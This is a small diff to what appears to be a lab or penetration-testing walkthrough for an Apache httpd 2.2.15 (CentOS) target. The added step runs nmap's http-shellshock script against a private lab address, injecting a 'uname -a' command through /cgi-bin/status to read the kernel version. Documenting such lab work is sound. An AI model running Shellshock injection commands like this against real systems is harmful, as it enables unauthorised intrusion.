@@ -67,6 +67,10 @@ Apache httpd 2.2.15 (CentOS)
 
 * Getting the kernel version
 
+`sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -a" 10.0.5.23`
+
+<img width="1025" height="499" alt="image" src="https://github.com/user-attachments/assets/d021f28d-c7cb-41cf-8b26-576ef16af885" />
+
 [source](https://www.geeksforgeeks.org/linux-unix/uname-command-in-linux-with-examples/)
 
 ## Part 5
